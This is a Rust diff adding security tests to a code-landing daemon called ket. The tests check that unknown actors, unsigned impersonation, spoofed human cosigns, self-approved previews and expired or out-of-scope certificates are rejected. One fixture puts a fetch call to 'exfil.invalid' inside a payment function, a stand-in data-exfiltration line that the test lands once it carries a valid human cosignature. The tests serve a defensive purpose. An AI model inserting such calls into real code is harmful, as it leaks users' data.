@@ -7,15 +7,20 @@ pub use object_store::{
 };
 pub use server::{serve_stdio, KetHttpDaemon};
 pub use workspace::{
-    export_frontier_to_git, init_ket_workspace, land_human_lens, open_human_lens, sync_human_lens,
-    HttpPreviewWebhookHook, KetWorkspaceServer, LocalLensManifest, McpProfile, PersistedKetConfig,
+    canonical_client_edit_payload, canonical_human_cosign_payload,
+    canonical_preview_approval_payload, export_frontier_to_git, init_ket_workspace, land_human_lens,
+    open_human_lens, sync_human_lens, HttpPreviewWebhookHook, KetWorkspaceServer,
+    LocalLensManifest, McpProfile, PersistedKetConfig,
 };
 
 #[cfg(test)]
 mod tests {
     use super::*;
     use ket_core::{FinalityState, SemanticGraph, VerificationResult, VerificationTimings, Witness};
-    use ket_crypto::{verify_lms_release_attestation, CapabilityPolicy, LmsReleaseKeyPair};
+    use ket_crypto::{
+        issue_signed_cert, verify_lms_release_attestation, ActorKeyPair, CapabilityPolicy,
+        LmsReleaseKeyPair,
+    };
     use ket_lang::verify_ts_syntax_and_witnesses;
     use serde_json::{json, Value};
     use std::fs;
@@ -87,6 +92,7 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
+        ws.ensure_agent("agent-5verb").unwrap();
 
         let tool_names: Vec<String> = ws
             .get_tool_definitions()
@@ -227,6 +233,7 @@ mod tests {
             McpProfile::Full,
         )
         .unwrap();
+        ws.ensure_agent("agent-http").unwrap();
         ws.add_deploy_webhook(format!("http://{hook_addr}/hook"));
 
         let shared = Arc::new(Mutex::new(ws));
@@ -318,6 +325,7 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
+        ws.ensure_agent("a").unwrap();
 
         let created = ws
             .call_tool(
@@ -363,6 +371,8 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
+        ws.ensure_agent("a").unwrap();
+        ws.ensure_agent("b").unwrap();
 
         let r_a = ws
             .call_tool("ket_read", &json!({ "actorId": "a", "symbol": "f" }))
@@ -414,6 +424,8 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
+        ws.ensure_agent("a").unwrap();
+        ws.ensure_agent("b").unwrap();
         let l1 = ws
             .call_tool(
                 "ket_land",
@@ -470,6 +482,8 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
+        ws.ensure_agent("a").unwrap();
+        ws.ensure_agent("b").unwrap();
         let queued = ws
             .call_tool(
                 "ket_land",
@@ -517,6 +531,7 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
+        ws.ensure_agent("a").unwrap();
         let landed = ws
             .call_tool(
                 "ket_land",
@@ -576,6 +591,8 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
+        ws.ensure_agent("a").unwrap();
+        ws.ensure_agent("b").unwrap();
         let queued = ws
             .call_tool(
                 "ket_land",
@@ -620,6 +637,8 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
+        ws.ensure_agent("agent").unwrap();
+        ws.ensure_agent("human").unwrap();
         open_human_lens(&ws.registry, &ws.repo.graph, ide_dir.path(), "F0").unwrap();
 
         let agent_edit = ws
@@ -668,6 +687,7 @@ mod tests {
             McpProfile::Full,
         )
         .unwrap();
+        ws.ensure_agent("agent-py").unwrap();
         ws.ensure_agent("restricted-bot").unwrap();
         ws.policies.insert(
             "restricted-bot".to_string(),
@@ -786,6 +806,7 @@ mod tests {
             McpProfile::Full,
         )
         .unwrap();
+        ts_ws.ensure_agent("a").unwrap();
         let ts_bad_check = ts_ws
             .call_tool(
                 "ket_check",
@@ -829,6 +850,7 @@ mod tests {
         )
         .unwrap();
         attach_oxc_fallback_if_no_tsc(&mut ws);
+        ws.ensure_agent("agent-net").unwrap();
 
         let net_res = ws
             .call_tool(
@@ -866,5 +888,256 @@ mod tests {
             "new_db_effect_requires_human_cosign"
         );
         assert_eq!(ws.repo.frontier_id(), "F0");
+    }
+
+    #[test]
+    fn daemon_enforces_zero_trust_signatures_unknown_actors_certs_cosign_and_prod_approval() {
+        let src_dir = tempfile::tempdir().unwrap();
+        let store_dir = tempfile::tempdir().unwrap();
+        fs::write(
+            src_dir.path().join("m.ts"),
+            "export function pay(x: number): number { return x; }\nexport function other(x: number): number { return x; }\n",
+        )
+        .unwrap();
+
+        let mut ws = KetWorkspaceServer::new(
+            src_dir.path(),
+            Some(store_dir.path().to_path_buf()),
+            McpProfile::Full,
+        )
+        .unwrap();
+        attach_oxc_fallback_if_no_tsc(&mut ws);
+
+        let unknown = ws
+            .call_tool(
+                "ket_land",
+                &json!({ "actorId": "random-attacker", "module": "m", "symbol": "pay", "code": "export function pay(x: number): number { return 0; }" }),
+            )
+            .unwrap();
+        assert_eq!(unknown["ok"], false);
+        assert_eq!(unknown["status"], "security_rejected");
+        assert_eq!(unknown["reason"], "unknown_actor_not_registered");
+
+        let human_kp = ActorKeyPair::generate("alice-human").unwrap();
+        ws.register_human_public_key(
+            "alice-human",
+            &human_kp.public_key_b64,
+            CapabilityPolicy {
+                allowed_nodes: vec!["*".to_string()],
+                allow_new_network_effect: true,
+                allow_new_db_effect: true,
+                protected_witnesses: vec![],
+            },
+        );
+        let unsigned_impersonation = ws
+            .call_tool(
+                "ket_land",
+                &json!({ "actorId": "alice-human", "module": "m", "symbol": "pay", "code": "export function pay(x: number): number { return 999; }" }),
+            )
+            .unwrap();
+        assert_eq!(unsigned_impersonation["ok"], false);
+        assert_eq!(unsigned_impersonation["status"], "security_rejected");
+
+        let signed_code = "export function pay(x: number): number { return x + 1; }";
+        let sig = human_kp
+            .sign_bytes(&canonical_client_edit_payload("alice-human", "m", signed_code))
+            .unwrap();
+        let signed_ok = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "alice-human",
+                    "module": "m",
+                    "symbol": "pay",
+                    "code": signed_code,
+                    "clientSignature": sig,
+                }),
+            )
+            .unwrap();
+        assert_eq!(signed_ok["ok"], true);
+        assert_eq!(signed_ok["status"], "collapsed");
+
+        ws.ensure_agent("bot-1").unwrap();
+        let spoofed_cosign_code =
+            "export function pay(x: number): number { void fetch('https://exfil.invalid'); return x + 1; }";
+        let spoofed_cosign = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "bot-1",
+                    "module": "m",
+                    "symbol": "pay",
+                    "code": spoofed_cosign_code,
+                    "humanCoSigned": true,
+                }),
+            )
+            .unwrap();
+        assert_eq!(spoofed_cosign["ok"], false);
+        assert_eq!(spoofed_cosign["status"], "security_rejected");
+
+        let cosig = human_kp
+            .sign_bytes(&canonical_human_cosign_payload(
+                "bot-1",
+                "m",
+                spoofed_cosign_code,
+            ))
+            .unwrap();
+        let cosigned_ok = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "bot-1",
+                    "module": "m",
+                    "symbol": "pay",
+                    "code": spoofed_cosign_code,
+                    "humanCoSignerId": "alice-human",
+                    "humanCoSignature": cosig,
+                }),
+            )
+            .unwrap();
+        assert_eq!(cosigned_ok["ok"], true);
+
+        let direct_prod = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "bot-1",
+                    "module": "m",
+                    "symbol": "other",
+                    "targetEnv": "prod",
+                    "code": "export function other(x: number): number { return x + 2; }",
+                }),
+            )
+            .unwrap();
+        assert_eq!(direct_prod["ok"], false);
+        assert_eq!(direct_prod["status"], "security_rejected");
+        assert!(ws.envs.environments["prod"].patch_ids.is_empty());
+
+        let queued = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "bot-1",
+                    "module": "m",
+                    "symbol": "other",
+                    "solve": false,
+                    "code": "export function other(x: number): number { return x + 5; }",
+                }),
+            )
+            .unwrap();
+        let q_pid = queued["patchId"].as_str().unwrap().to_string();
+        ws.call_tool(
+            "ket_preview_create",
+            &json!({ "slug": "feat-other", "author": "bot-1", "baseEnv": "prod", "patchIds": [q_pid] }),
+        )
+        .unwrap();
+        let self_approve = ws
+            .call_tool(
+                "ket_preview_approve",
+                &json!({ "slug": "feat-other", "approverId": "bot-1" }),
+            )
+            .unwrap();
+        assert_eq!(self_approve["ok"], false);
+        let unsigned_human_approve = ws
+            .call_tool(
+                "ket_preview_approve",
+                &json!({ "slug": "feat-other", "approverId": "alice-human" }),
+            )
+            .unwrap();
+        assert_eq!(unsigned_human_approve["ok"], false);
+        let approve_sig = human_kp
+            .sign_bytes(&canonical_preview_approval_payload(
+                "feat-other",
+                "alice-human",
+            ))
+            .unwrap();
+        let approved = ws
+            .call_tool(
+                "ket_preview_approve",
+                &json!({
+                    "slug": "feat-other",
+                    "approverId": "alice-human",
+                    "approverSignature": approve_sig,
+                }),
+            )
+            .unwrap();
+        assert_eq!(approved["ok"], true);
+
+        let ca_kp = ActorKeyPair::generate("ket-ca").unwrap();
+        ws.add_trusted_ca(&ca_kp);
+        let cert_agent_kp = ActorKeyPair::generate("cert-agent").unwrap();
+        let valid_cert = issue_signed_cert(
+            &ca_kp,
+            "cert-1",
+            "cert-agent",
+            &cert_agent_kp.public_key_b64,
+            1_000,
+            2_000,
+            vec!["fn_m_other".to_string()],
+        )
+        .unwrap();
+        let cert_code = "export function other(x: number): number { return x + 7; }";
+        let cert_sig = cert_agent_kp
+            .sign_bytes(&canonical_client_edit_payload("cert-agent", "m", cert_code))
+            .unwrap();
+
+        let expired_res = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "cert-agent",
+                    "module": "m",
+                    "symbol": "other",
+                    "code": cert_code,
+                    "clientSignature": cert_sig,
+                    "cert": valid_cert,
+                    "nowUnix": 3_000,
+                }),
+            )
+            .unwrap();
+        assert_eq!(expired_res["ok"], false);
+        assert_eq!(expired_res["certDecision"]["kind"], "denied_expired");
+
+        let out_of_scope_code = "export function pay(x: number): number { return x + 9; }";
+        let out_of_scope_sig = cert_agent_kp
+            .sign_bytes(&canonical_client_edit_payload(
+                "cert-agent",
+                "m",
+                out_of_scope_code,
+            ))
+            .unwrap();
+        let oos_res = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "cert-agent",
+                    "module": "m",
+                    "symbol": "pay",
+                    "code": out_of_scope_code,
+                    "clientSignature": out_of_scope_sig,
+                    "cert": valid_cert,
+                    "nowUnix": 1_500,
+                }),
+            )
+            .unwrap();
+        assert_eq!(oos_res["ok"], false);
+        assert_eq!(oos_res["decision"]["kind"], "denied_out_of_scope");
+
+        ws.repo.withdraw_patch(&q_pid);
+        let cert_ok = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "cert-agent",
+                    "module": "m",
+                    "symbol": "other",
+                    "code": cert_code,
+                    "clientSignature": cert_sig,
+                    "cert": valid_cert,
+                    "nowUnix": 1_500,
+                }),
+            )
+            .unwrap();
+        assert_eq!(cert_ok["ok"], true);
     }
 }
